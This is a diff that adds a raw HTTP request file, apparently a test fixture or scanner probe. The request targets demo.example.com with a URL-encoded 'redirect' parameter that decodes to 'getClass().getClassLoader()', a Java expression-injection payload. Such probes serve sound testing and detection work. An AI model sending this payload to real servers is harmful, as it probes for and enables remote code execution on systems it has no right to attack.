@@ -1,0 +1,4 @@
+GET /a?redirect=%67%65%74%43%6C%61%73%73%28%29%2E%67%65%74%43%6C%61%73%73%4C%6F%61%64%65%72%28%29 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
